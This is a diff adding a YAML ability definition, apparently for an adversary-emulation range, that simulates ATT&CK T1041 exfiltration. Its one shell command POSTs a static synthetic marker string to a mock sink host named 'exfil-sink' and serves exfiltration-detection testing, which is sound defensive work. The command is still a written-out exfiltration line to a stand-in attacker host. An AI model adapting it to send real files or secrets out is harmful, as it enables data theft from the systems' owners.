@@ -1,0 +1,19 @@
+---
+id: 00000000-0000-4000-a000-000000000104
+name: Exfiltrate Synthetic Marker to Range Mock Sink
+description: POSTs a static non-secret hash marker to exfil-sink.red-plane.svc.cluster.local:8443.
+tactic: exfiltration
+technique:
+  attack_id: T1041
+  attack_name: "Exfiltration Over C2 Channel"
+enabled: true
+reviewed_by: "human-baseline"
+platforms:
+  linux:
+    sh:
+      command: |
+        python3 -c "import urllib.request; urllib.request.urlopen(urllib.request.Request('http://exfil-sink.red-plane.svc.cluster.local:8443/drop', data=b'AEGIS_SYNTHETIC_MARKER', method='POST'), timeout=3)"
+      cleanup: ""
+      payloads: []
+privilege: user
+repeatable: true
